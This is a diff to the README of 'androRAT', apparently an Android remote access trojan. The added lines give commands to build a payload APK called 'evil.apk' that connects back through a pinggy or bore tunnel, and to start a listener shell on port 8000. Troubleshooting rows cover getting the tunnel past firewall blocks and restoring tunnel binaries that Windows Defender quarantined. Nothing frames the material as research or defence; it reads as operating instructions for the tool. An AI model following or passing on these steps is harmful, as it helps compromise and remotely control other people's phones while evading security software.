@@ -260,12 +260,10 @@ Alternatives:
     https://dashboard.pinggy.io → **Manage Tokens** (or use the token shown in
     **Configure Tunnel**), then run
     `python androRAT.py --build --tunnel pinggy --tunnel-token <TOKEN> -o evil.apk`.
-    The same token works in the dashboard's own command builder: pick tunnel
-    type **TCP**, local address `127.0.0.1:8000`, and copy the generated
-    command — run it in a second window and note the `tcp://host:port` it
-    prints, then build with
-    `python androRAT.py --build -i <host> -p <port> -o evil.apk` and listen
-    with `python androRAT.py --shell -i 0.0.0.0 -p 8000`.
+    The token logs the tunnel in as you (stable subdomain, dashboard's
+    **Active Tunnels** page shows your URL). ssh may still print a password
+    prompt on some machines — the tool answers it automatically where it can
+    and otherwise prints a reminder to type any password (e.g. `pinggy`).
 * Direct `-i <public IP> -p <port>` if your ISP gives you a real public IP
   with port forwarding on the router.
 
@@ -374,6 +372,7 @@ Typed at `Interpreter:/>` (or the web console command bar):
 | `pyngrok not found` / `Run pip3 install -r requirements.txt` | outdated checkout from before the overhaul | `git pull` — the current server is stdlib-only and ngrok support is gone (see the Tunnels section) |
 | `bore did not report an endpoint ... could not connect to bore.pub:7835 ... timed out` | firewall/ISP blocking bore's control port (7835 outbound) | use `--tunnel pinggy` (ssh on port 443, rarely blocked), try another network (mobile hotspot is a quick test), or a different `--tunnel-port` |
 | `tcp@free.pinggy.io's password:` prompt, then `Connection closed by ... port 443` | the ssh login waits for a password and the server's grace timer (~30s) closed the connection | when the prompt appears, type any password (e.g. `pinggy`) and press Enter — or skip it entirely with `--tunnel-token <TOKEN>` |
+| Tunnel starts (`Allocated port ...`) but no `tcp://` URL in the window | the URL line was not captured | read the URL from https://dashboard.pinggy.io → **Active Tunnels** (or rerun the ssh command manually), then `python androRAT.py --build -i <host-from-url> -p <port-from-url> -o evil.apk` and `python androRAT.py --shell -i 0.0.0.0 -p 8000` |
 | Where is the web console? | it starts with the server | any server run prints `[INFO] Web console at http://127.0.0.1:8787` — open that URL in a browser (same machine); allow Python through Windows Firewall; use `--web-host 0.0.0.0 --web-token <secret>` to reach it from other devices |
 | Tunnel: `Failed - Virus detected` on `bore-*.zip` (Windows) | Defender false positive on unsigned tunnel binaries | Windows Security → Virus & threat protection → **Protection history** → the blocked item → **Actions → Restore** (official `ekzhang/bore` releases only), or skip the download with `--tunnel pinggy` |
 | Tunnel: `port already in use` (bore) | pinned public port taken | pick another `--tunnel-port` and rebuild |
